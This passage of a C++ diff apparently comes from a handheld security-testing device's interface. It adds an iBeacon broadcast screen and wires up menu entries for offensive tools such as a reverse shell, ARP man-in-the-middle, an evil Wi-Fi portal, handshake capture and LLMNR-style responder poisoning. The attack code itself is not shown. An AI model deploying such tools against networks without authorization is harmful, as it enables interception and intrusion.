+    if (which_bin("btmgmt").empty())
+        return make_info(vm, assets, "iBeacon",
+                         "btmgmt (bluez) is not installed.\n\nIt is needed to register the BLE "
+                         "advertisement.");
+    // Flags AD (020106) + Apple manufacturer iBeacon prefix + sample UUID + major/minor/tx.
+    const std::string uuid = "e2c56db5dffb48d2b060d0f5a71096e0";  // well-known sample
+    const std::string advhex = "020106" "1aff4c000215" + uuid + "0000" "0000" "c5";
+    return make_run(vm, assets, "iBeacon",
+                    ibeacon_worker(advhex, "UUID " + uuid + " major 0 minor 0"), tool_help(id));
+}
+
 Screen make_sip_options(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::SipOptions;
     if (st.name == "run") {
@@ -6557,6 +7146,8 @@ Screen make_none(VM& vm, AssetManager& assets, const Stage& st) {
 // ---------------------------------------------------------------------------------------------
 // Public API
 // ---------------------------------------------------------------------------------------------
+
+std::string tool_help_text(model::ToolId id) { return tool_help(id); }
 
 std::unique_ptr<screen::KvxScreen> make_channel_tool_menu(viewmodel::BaseViewModel& vm, AssetManager& assets) {
     const auto& ch = vm.current_channel();
@@ -6850,6 +7441,22 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
     case ToolId::LdapRead: return make_ldap_read(vm, assets, st);
     case ToolId::WebCrawler: return make_web_crawler(vm, assets, st);
     case ToolId::Cctv: return make_cctv(vm, assets, st);
+    case ToolId::NetResponder: return make_responder(vm, assets, st);
+    case ToolId::NetReverseShell: return make_reverse_shell(vm, assets, st);
+    case ToolId::NetEapSniff: return make_eap_sniff(vm, assets, st);
+    case ToolId::NetSsdpPoison: return make_ssdp_poison(vm, assets, st);
+    case ToolId::NetSmbEnum: return make_smb_enum(vm, assets, st);
+    case ToolId::NetSwitchDns: return make_switch_dns(vm, assets, st);
+    case ToolId::NetArpMitm: return make_arp_mitm(vm, assets, st);
+    case ToolId::NetReverseTunnel: return make_reverse_tunnel(vm, assets, st);
+    case ToolId::WifiChangeMac: return make_change_mac(vm, assets, st);
+    case ToolId::WifiSniffer: return make_wifi_sniffer(vm, assets, st);
+    case ToolId::WifiHandshake: return make_wifi_handshake(vm, assets, st);
+    case ToolId::WifiEvilPortal: return make_evil_portal(vm, assets, st);
+    case ToolId::WifiPassRecovery: return make_pass_recovery(vm, assets, st);
+    case ToolId::WifiProbes: return make_wifi_probes(vm, assets, st);
+    case ToolId::WifiKvxgotchi: return make_kvxgotchi(vm, assets, st);
+    case ToolId::BleIBeacon: return make_ibeacon(vm, assets, st);
 
     // --- BLE -----------------------------------------------------------------------------
     case ToolId::BleScan:
